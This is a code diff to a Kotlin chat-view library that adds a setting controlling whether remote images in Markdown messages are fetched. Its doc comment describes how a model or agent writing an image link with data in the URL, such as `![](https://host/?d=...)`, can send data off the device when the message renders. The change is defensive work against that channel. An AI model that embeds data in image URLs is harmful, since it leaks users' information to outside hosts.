@@ -14,6 +14,7 @@ package com.abracode.chatview
 // through its ChatContentSource's config channel (the security boundary - a document is data and must not name what
 // the host executes or connects to).
 
+import com.abracode.richtext.RichTextRemoteImages
 import kotlinx.serialization.json.JsonObject
 import kotlinx.serialization.json.JsonPrimitive
 import kotlinx.serialization.json.booleanOrNull
@@ -32,6 +33,7 @@ class ChatConfiguration(
     val placeholder: String = "Message",
     val submitOn: SubmitPolicy = SubmitPolicy.RETURN,
     val surfaces: Surfaces = Surfaces(),
+    val remoteImages: RemoteImages = RemoteImages.AUTOMATIC,
     val readOnly: Boolean = false,
     /** The transcript find bar and its button; a host-injected `search` query still highlights when off. */
     val showFindBar: Boolean = true,
@@ -64,6 +66,33 @@ class ChatConfiguration(
 
         companion object {
             fun fromWire(value: String?): SubmitPolicy? = entries.firstOrNull { it.wire == value }
+        }
+    }
+
+    /**
+     * When images in message Markdown are fetched from the network (http / https). A fetch tells the image's host
+     * that the message was shown, and the URL can carry anything the author put in it - so a model or agent writing
+     * `![](https://host/?d=...)` can send data off the device the moment its message renders. `automatic` (default):
+     * fetched at once. `on-click`: a placeholder names the image's host until the reader taps it. `never`: not
+     * fetched. `data:` images always show. A present but unrecognized value parses as `on-click`, so a typo never
+     * turns the protection off. Applies to every Markdown surface of the transcript: messages, thoughts, tool-call
+     * details and captions.
+     */
+    enum class RemoteImages(val wire: String) {
+        AUTOMATIC("automatic"),
+        ON_CLICK("on-click"),
+        NEVER("never");
+
+        /** The RichText policy that implements this setting. */
+        internal val richText: RichTextRemoteImages
+            get() = when (this) {
+                AUTOMATIC -> RichTextRemoteImages.AUTOMATIC
+                ON_CLICK -> RichTextRemoteImages.ON_CLICK
+                NEVER -> RichTextRemoteImages.NEVER
+            }
+
+        companion object {
+            fun fromWire(value: String?): RemoteImages? = entries.firstOrNull { it.wire == value }
         }
     }
 
@@ -175,6 +204,23 @@ class ChatConfiguration(
                 diffs = diffsMode,
             )
 
+            // Absent means automatic. PRESENT but unrecognized - a typo such as "onClick", "off", false or null - means
+            // on-click: whoever set the key meant to restrict fetching, and a typo must not quietly turn the
+            // protection off.
+            val remoteImagesRaw = dictionary["remoteImages"]
+            val remoteImages = if (remoteImagesRaw == null) {
+                RemoteImages.AUTOMATIC
+            } else {
+                RemoteImages.fromWire(dictionary.stringOrNull("remoteImages")) ?: run {
+                    val shown = (remoteImagesRaw as? JsonPrimitive)?.content ?: remoteImagesRaw.toString()
+                    logger.log(
+                        "Chat remoteImages '$shown' is not automatic, on-click or never; using on-click",
+                        ChatLogLevel.WARNING,
+                    )
+                    RemoteImages.ON_CLICK
+                }
+            }
+
             val readOnly = dictionary.boolOrNull("readOnly") ?: false
             val showFindBar = dictionary.boolOrNull("showFindBar") ?: true
             // A pre-populated transcript in `content` - a preview / testing convenience only. Kept RAW so it is not
@@ -194,6 +240,7 @@ class ChatConfiguration(
                 placeholder = placeholder,
                 submitOn = submitOn,
                 surfaces = surfaces,
+                remoteImages = remoteImages,
                 readOnly = readOnly,
                 showFindBar = showFindBar,
                 initialContentRaw = initialContentRaw,
